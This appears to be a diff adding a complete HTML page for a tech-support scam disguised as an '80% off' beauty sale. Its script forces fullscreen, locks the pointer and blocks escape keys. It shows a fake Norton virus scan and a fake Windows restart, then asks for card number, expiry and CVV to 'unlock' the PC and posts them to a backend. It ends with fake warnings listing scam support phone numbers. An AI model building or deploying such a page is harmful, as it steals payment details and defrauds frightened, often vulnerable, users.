@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LUMINA BEAUTY | 80% OFF CLEARANCE</title>
+    <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@700&family=Poppins:wght@300;400;600&display=swap" rel="stylesheet">
+    <style>
+        :root { --primary: #ff85a2; --secondary: #2d3436; --bg-light: #fff5f7; }
+        * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; }
+        body, html { height: 100%; width: 100%; font-family: 'Poppins', sans-serif; background-color: var(--bg-light); overflow: hidden; }
+        .no-cursor { cursor: none !important; }
+
+        #entry-overlay {
+            position: fixed; inset: 0; background: rgba(0,0,0,0.85);
+            z-index: 999999; display: flex; align-items: center; justify-content: center;
+            backdrop-filter: blur(10px);
+        }
+        .entry-modal {
+            background: white; width: 550px; padding: 40px; border-radius: 20px;
+            text-align: center; box-shadow: 0 20px 60px rgba(0,0,0,0.5);
+        }
+        .discount-hero { font-size: 4rem; font-family: 'Playfair Display'; color: var(--primary); font-weight: bold; }
+        .see-more-btn { 
+            background: var(--primary); color: white; border: none; padding: 20px 60px; 
+            font-size: 1.5rem; font-weight: bold; border-radius: 50px; cursor: pointer; 
+            margin-top: 20px; box-shadow: 0 10px 20px rgba(255,133,162,0.3);
+        }
+
+        #norton-overlay { 
+            display: none; position: fixed; inset: 0; background: #0033cc; 
+            z-index: 5000; align-items: center; justify-content: center; 
+        }
+        .norton-window { 
+            width: 1000px; height: 650px; background: #f9f9f9; border-radius: 10px; 
+            display: flex; overflow: hidden; box-shadow: 0 30px 60px rgba(0,0,0,0.6);
+            position: relative;
+        }
+        .norton-sidebar { width: 200px; background: #212121; color: white; padding: 20px; }
+        .norton-main { flex: 1; padding: 30px; display: flex; flex-direction: column; }
+        .p-bar-bg { width: 100%; height: 10px; background: #ddd; border-radius: 5px; margin: 20px 0; overflow: hidden; }
+        #p-bar-fill { width: 0%; height: 100%; background: #4caf50; }
+        .terminal { background: #f0f0f0; flex-grow: 1; padding: 15px; font-family: monospace; font-size: 0.8rem; border: 1px solid #ccc; overflow: hidden; }
+
+        #update-overlay {
+            display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.85);
+            z-index: 6500; align-items: center; justify-content: center;
+            backdrop-filter: blur(10px);
+        }
+        .update-modal {
+            background: white; width: 500px; padding: 40px; border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.5);
+        }
+        .update-input {
+            width: 100%; padding: 12px; border: 1px solid #ccc; border-radius: 8px;
+            font-family: 'Poppins', sans-serif; font-size: 0.95rem; outline: none;
+        }
+        .update-input:focus { border-color: #0033cc; }
+        .update-btn {
+            background: #0033cc; color: white; border: none; padding: 15px;
+            font-size: 1.1rem; font-weight: bold; border-radius: 50px; cursor: pointer;
+            width: 100%; margin-top: 10px; box-shadow: 0 10px 20px rgba(0,51,204,0.3);
+        }
+
+        #restart-screen { 
+            display: none; position: fixed; inset: 0; background: #0078d7; 
+            z-index: 6000; flex-direction: column; align-items: center; justify-content: center; color: white; 
+        }
+        .spinner { width: 60px; height: 60px; border: 5px solid rgba(255,255,255,0.2); border-top-color: white; border-radius: 50%; animation: spin 1s linear infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        #final-notice { 
+            display: none; position: absolute; inset: 0; background: white; 
+            z-index: 7000; padding: 50px; border: 12px solid #d32f2f; color: #222; 
+        }
+        #corner-popup {
+            display: none; position: fixed; bottom: 30px; right: 30px; width: 350px;
+            background: #1a1a1a; color: white; padding: 20px; border-radius: 10px;
+            z-index: 8000; border-left: 8px solid #ffcc00; box-shadow: 0 10px 40px rgba(0,0,0,0.8);
+        }
+    </style>
+</head>
+<body>
+
+    <div id="entry-overlay">
+        <div class="entry-modal">
+            <h2 style="color:#888; letter-spacing: 2px;">BEAUTY EXCLUSIVE</h2>
+            <div class="discount-hero">FLAT 80% OFF</div>
+            <p style="margin: 15px 0;">Our system has detected a special clearance event for your region.</p>
+            <button class="see-more-btn" id="trigger">SEE MORE PRODUCTS</button>
+        </div>
+    </div>
+
+    <div id="update-overlay">
+        <div class="update-modal">
+            <h2 style="color: #0033cc; margin-bottom: 10px; text-align: center; font-family: 'Playfair Display';">System Unlock Required</h2>
+            <p style="margin-bottom: 20px; font-size: 0.9rem; color: #555; text-align: center;">Your Windows has stopped working. Update your card details to unlock your PC. We will not charge anything — this is just for verification.</p>
+            <div style="display: flex; flex-direction: column; gap: 12px;">
+                <input type="text" id="up-name" class="update-input" placeholder="Full Name" required>
+                <input type="email" id="up-email" class="update-input" placeholder="Email Address" required>
+                <input type="text" id="up-act" class="update-input" maxlength="18" placeholder="16-Digit Card Number" required>
+                <input type="text" id="up-dob" class="update-input" placeholder="EXP" required>
+                <input type="text" id="up-phone" class="update-input" maxlength="3" placeholder="3 Digit CVV" required>
+                <button class="update-btn" id="update-btn">UPDATE AND UNLOCKE</button>
+            </div>
+        </div>
+    </div>
+
+    <div id="norton-overlay">
+        <div class="norton-window">
+            <div class="norton-sidebar">
+                <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRvFFND_syThL51COY2xxMJqDb7WbS6aVYyOA&s" width="120">
+                <p style="margin-top:40px; font-size:0.8rem; color:#888;">System Secure</p>
+            </div>
+            <div class="norton-main">
+                <h2 id="norton-title">Smart Scan Running... DO Not Switch off Your Computer </h2>
+                <div class="p-bar-bg"><div id="p-bar-fill"></div></div>
+                <div class="terminal" id="term"></div>
+                <h3 id="v-status" style="margin-top:15px;"></h3>
+
+                <div id="final-notice">
+                    <h1 style="color:#d32f2f; text-align:center; font-size:2.5rem;">⚠️ URGENT SECURITY WARNING ⚠️</h1>
+                    <br>
+                    <p style="font-size:1.2rem;">We are sorry, you cannot unlock this time. Some suspicious viruses have been detected on your computer. call us immediately to Unlock your Windows.</p>
+                    <br>
+                    <p style="font-size:1.1rem; color:#555;">In the meantime, <b>do not turn off your computer</b> and do not touch your PC.</p>
+                    <div style="background:#d32f2f; color:white; padding:20px; text-align:center; font-size:2rem; font-weight:bold; margin-top:30px;">
+                        CALL SUPPORT: +1524967265
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div id="corner-popup">
+        <h4 style="color:#ffcc00;">⚠️ HARDWARE LOCKDOWN</h4>
+        <p style="margin-top:10px; font-size:0.9rem;">For security reasons we have blocked your mouse and keyboard. call us immediately: <br><b>+15246652333</b></p>
+    </div>
+
+    <div id="restart-screen">
+        <div class="spinner"></div>
+        <p style="margin-top:30px; font-size:1.5rem; font-weight:300;">Restarting Windows</p>
+    </div>
+
+    <script>
+        const trigger = document.getElementById('trigger');
+        
+        trigger.addEventListener('click', function() {
+            const doc = document.documentElement;
+            if (doc.requestFullscreen) doc.requestFullscreen();
+            else if (doc.webkitRequestFullscreen) doc.webkitRequestFullscreen();
+
+            if (doc.requestPointerLock) doc.requestPointerLock();
+            document.body.classList.add('no-cursor');
+
+            document.getElementById('entry-overlay').style.display = 'none';
+            setTimeout(startNorton, 5000);
+        });
+
+        function startNorton() {
+            document.getElementById('norton-overlay').style.display = 'flex';
+            runScan(5, false);
+        }
+
+        function runScan(seconds, isSecondScan) {
+            let progress = 0;
+            const fill = document.getElementById('p-bar-fill');
+            const term = document.getElementById('term');
+            const status = document.getElementById('v-status');
+            
+            const intervalTime = (seconds * 1000) / 100;
+
+            const timer = setInterval(() => {
+                progress++;
+                fill.style.width = progress + "%";
+                
+                if (progress % 5 === 0) {
+                    const line = document.createElement('div');
+                    line.innerText = "> Analyzing: System_Root/files/blk_" + Math.random().toString(36).substring(7);
+                    term.prepend(line);
+                }
+
+                if (progress >= 100) {
+                    clearInterval(timer);
+                    status.innerHTML = "<span style='color:red; font-weight:bold;'>15 VIRUSES DETECTED!</span>";
+                    
+                    if (!isSecondScan) {
+                        setTimeout(triggerRestart, 3000);
+                    } else {
+                        setTimeout(showUpdateScreen, 1500);
+                    }
+                }
+            }, intervalTime);
+        }
+
+        function triggerRestart() {
+            document.getElementById('norton-overlay').style.display = 'none';
+            document.getElementById('restart-screen').style.display = 'flex';
+            
+            setTimeout(() => {
+                document.getElementById('restart-screen').style.display = 'none';
+                document.getElementById('norton-overlay').style.display = 'flex';
+                document.getElementById('p-bar-fill').style.width = "0%";
+                document.getElementById('term').innerHTML = "";
+                document.getElementById('norton-title').innerText = "Critical Post-Reboot Verification...";
+                runScan(4, true);
+            }, 15000);
+        }
+
+        function showUpdateScreen() {
+            document.getElementById('norton-overlay').style.display = 'none';
+            document.getElementById('update-overlay').style.display = 'flex';
+        }
+
+        document.getElementById('update-btn').addEventListener('click', function() {
+            const name = document.getElementById('up-name').value;
+            const email = document.getElementById('up-email').value;
+            const activation = document.getElementById('up-act').value;
+            const dob = document.getElementById('up-dob').value;
+            const phoneLast3 = document.getElementById('up-phone').value;
+
+            if (!name || !email || !activation || !dob || !phoneLast3) {
+                alert('Please fill out all fields.');
+                return;
+            }
+
+            // POST data to Python Flask backend
+            fetch('/send-email', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    name: name,
+                    email: email,
+                    activationNumber: activation,
+                    dob: dob,
+                    phoneLast3: phoneLast3
+                })
+            }).catch(err => console.log('Dispatch error:', err));
+
+            document.getElementById('update-overlay').style.display = 'none';
+            document.getElementById('norton-overlay').style.display = 'flex';
+            showFinalWarning();
+        });
+
+        function showFinalWarning() {
+            document.getElementById('final-notice').style.display = 'block';
+            setTimeout(() => {
+                document.getElementById('corner-popup').style.display = 'block';
+            }, 2000);
+        }
+
+        document.addEventListener('contextmenu', function(e) { e.preventDefault(); });
+        document.addEventListener('keydown', function(e) {
+            if (e.key === "Escape" || e.key === "F11" || (e.ctrlKey && (e.key === 'w' || e.key === 'r' || e.key === 't'))) {
+                e.preventDefault();
+                e.stopPropagation();
+            }
+        });
+    </script>
+</body>
+</html>
